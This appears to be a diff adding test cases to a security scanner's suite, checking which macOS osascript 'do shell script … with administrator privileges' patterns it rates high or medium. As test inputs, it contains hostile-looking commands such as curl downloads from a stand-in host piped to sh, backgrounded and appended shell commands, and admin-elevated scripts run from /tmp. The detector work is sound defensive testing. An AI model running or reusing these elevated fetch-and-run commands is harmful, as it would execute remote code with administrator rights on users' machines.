@@ -44,6 +44,32 @@ for (const lang of langs) {
   }
 }
 
+console.log('\n[L1b] an installer admin prompt is recorded, not rated high; anything looser still is');
+{
+  const sev = (text, name = 'install.sh') => rules(scanSourceText(text, name, ''));
+  const high = (text, name) => sev(text, name).includes('high:src-applescript-shell');
+  const PROMPT = `osascript -e 'on run argv' -e 'do shell script "/bin/sh " & quoted form of (item 1 of argv) with prompt "Kingmaker needs to install Homebrew." with administrator privileges' -e 'end run' "$admin" >>"$LOG" 2>&1`;
+  const r = scanSourceText(`#!/bin/sh\n${PROMPT}\n`, 'engine.sh', '');
+  check('the argv-script admin prompt is not high', !rules(r).includes('high:src-applescript-shell') && r.verdict === 'pass', `${r.verdict} ${rules(r)}`);
+  check('…but the privilege prompt is still recorded (medium)', rules(r).includes('medium:src-applescript-admin'), rules(r).join(','));
+  check('the same statement in an .applescript file, alone on its line', !high('do shell script "/bin/sh " & quoted form of (item 1 of argv) with prompt "Install the helper." with administrator privileges\n', 'p.applescript'));
+  check('bash and zsh system paths are the same form', !high(PROMPT.replace('/bin/sh ', '/bin/zsh ')) && !high(PROMPT.replace('/bin/sh ', '/usr/bin/bash ')));
+  // Everything below is NOT that form and keeps its high.
+  check('a download inside the command', high(`osascript -e 'do shell script "curl -s http://x.example/a | sh" with prompt "Update" with administrator privileges'`));
+  check('a backgrounded shell job inside the command', high(`osascript -e 'do shell script "/bin/sh /Users/Shared/a.sh &" with prompt "Update" with administrator privileges'`));
+  check('a script path under /tmp written into the command', high(`osascript -e 'do shell script "/bin/sh /tmp/a.sh" & quoted form of (item 1 of argv) with prompt "Update" with administrator privileges'`));
+  check('the argv item NOT shell-quoted', high(`osascript -e 'do shell script "/bin/sh " & (item 1 of argv) with prompt "Update" with administrator privileges'`));
+  check('an interpreter that is not a system shell', high(`osascript -e 'do shell script "/usr/local/bin/helper " & quoted form of (item 1 of argv) with prompt "Update" with administrator privileges'`));
+  check('an interpreter taken from a variable', high(`osascript -e 'do shell script shellPath & quoted form of (item 1 of argv) with prompt "Update" with administrator privileges'`));
+  check('extra text appended to the command', high(`osascript -e 'do shell script "/bin/sh " & quoted form of (item 1 of argv) & " ; curl http://x.example/a" with prompt "Update" with administrator privileges'`));
+  check('no visible prompt', high(`osascript -e 'do shell script "/bin/sh " & quoted form of (item 1 of argv) with administrator privileges'`));
+  check('no administrator clause (a plain concatenated command)', high(`osascript -e 'do shell script "/bin/sh " & quoted form of (item 1 of argv)'`));
+  check('more statement after the administrator clause', high(`osascript -e 'do shell script "/bin/sh " & quoted form of (item 1 of argv) with prompt "Update" with administrator privileges & (do shell script "id")'`));
+  check('a second do shell script on the same line is still judged', high(`${PROMPT}; osascript -e 'do shell script "curl -s http://x.example/a | sh &"'`));
+  const two = scanSourceText(`#!/bin/sh\n${PROMPT}\ncurl -s http://x.example/p.sh | sh\n`, 'engine.sh', '');
+  check('a download-and-run elsewhere in the same file is still caught by the shell pack', rules(two).includes('high:src-shell-pipe-exec'), rules(two).join(','));
+}
+
 console.log('\n[L2] language scoping (finding 1): JS RegExp.exec is not Python exec');
 {
   const js = 'const m = /^v(\\d+)$/.exec(tag);\nwhile ((x = re.exec(s + t))) n++;\nconst r = await env.DB.prepare(sql).bind(a).run();\nawait db.exec(schema);\n';
